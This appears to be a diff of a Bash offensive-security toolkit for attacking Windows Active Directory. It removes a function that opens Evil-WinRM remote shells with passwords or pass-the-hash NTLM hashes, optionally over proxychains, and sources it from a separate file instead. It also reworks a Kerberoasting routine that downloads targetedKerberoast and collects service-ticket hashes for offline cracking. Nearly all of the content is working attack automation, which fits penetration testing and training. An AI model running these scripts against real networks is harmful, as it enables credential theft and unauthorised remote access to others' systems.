@@ -6,6 +6,7 @@ source "$SCRIPTDIR/mimikatz.sh"
 source "$SCRIPTDIR/hashcat.sh"
 source "$SCRIPTDIR/kerbrute.sh"
 source "$SCRIPTDIR/ldap.sh"
+source "$SCRIPTDIR/evil_winrm.sh"
 
 download_spray_passwords() {
     if [[ ! -f "Spray-Passwords.ps1" ]]; then
@@ -340,49 +341,6 @@ perform_rbcd_windows() {
 
 }
 
-# WinRM runs on 5985 by default
-run_evil_winrm() {
-
-    if [[ -z "$target_ip" ]]; then
-        echo "Target IP is not set. Please set it before running"
-        return 1        
-    fi
-    local username_option=""
-    if [[ -z "$username" ]]; then
-        echo "Username is not set. Please set it before running"
-        return 1        
-    fi
-    username_option="-u $username"
-    local password_option=""
-    if [[ -z "$password" ]] || [[ $password == "''" ]]; then
-        echo "Password is not set. Ensure you are passing hashes"        
-        if [[ -z "$ntlm_hash" ]]; then
-            echo "NTLM hash is not set. Please set it before running"
-            return 1
-        else
-            password_option="-H ${ntlm_hash^^}"
-        fi  
-    else
-        password_option="-p '$password'"        
-    fi
-    if [[ ! -z "$use_proxychain" ]] && [[ "$use_proxychain" == "true" ]]; then
-        proxychain_command="proxychains -q "
-        echo "Running evil-winrm with proxychains"
-    else
-        proxychain_command=""
-
-    fi
-    echo "Checking if Evil-WinRM is already running for target $target_ip with username $username"
-    local test_username=$(echo "$username_option" | sed -E 's/\$//g')
-    if pgrep -f "evil-winrm -i $target_ip $test_username"; then
-        echo "Evil-WinRM is already running for target $target_ip"
-        return 0
-    fi
-    echo ${proxychain_command}evil-winrm -i "$target_ip" "$username_option" "$password_option"
-    eval ${proxychain_command}evil-winrm -i "$target_ip" "$username_option" "$password_option" | tee >(remove_color_to_log >> $log_dir/evil_winrm_${target_ip}.log)
-
-}   
-
 perform_target_kerberoast() {
     echo "Running Kerberoasting..."
     local url="https://github.com/ShutdownRepo/targetedKerberoast/archive/refs/heads/main.zip"
@@ -394,9 +352,9 @@ perform_target_kerberoast() {
         mv targetedKerberoast-main "$targetedKerberoast_dir"
         rm "$targetedKerberoast_dir.zip"
     fi
-    if [[ -z "$target_username" ]]; then
-        echo "Target user is not set. Please set it before running"
-        return 1
+    local request_user_option=""
+    if [[ ! -z "$target_username" ]]; then
+        request_user_option="--request-user $target_username"
     fi
     if [[ -z "$domain" ]] || [[ -z "$username" ]] || [[ -z "$password" ]]; then
         echo "Domain, username, password must be set before running"
@@ -407,13 +365,17 @@ perform_target_kerberoast() {
         return 1
     fi
     if [[ -z $hash_file ]]; then
-        hash_file="hashes.$target_username"
+        if [[ ! -z "$target_username" ]]; then
+            hash_file="hashes.kerberoast.$target_username"
+        else
+            hash_file="hashes.kerberoast.$domain.from_$username"
+        fi
     elif [[ -f $hash_file ]]; then
         echo "Hash file $hash_file already exists, skipping targetedKerberoast execution."
         return 0
     fi
     pushd "$targetedKerberoast_dir" || exit 1
-    python3 targetedKerberoast.py -v -d "$domain" -u "$username" -p "$password" --dc-ip "$dc_ip" -o "$hash_file"
+    python3 targetedKerberoast.py -v -d "$domain" -u "$username" -p "$password" --dc-ip "$dc_ip" -o "$hash_file" $request_user_option
     popd || exit 1
     if [[ -f "$targetedKerberoast_dir/$hash_file" ]]; then
         cp -f "$targetedKerberoast_dir/$hash_file" .
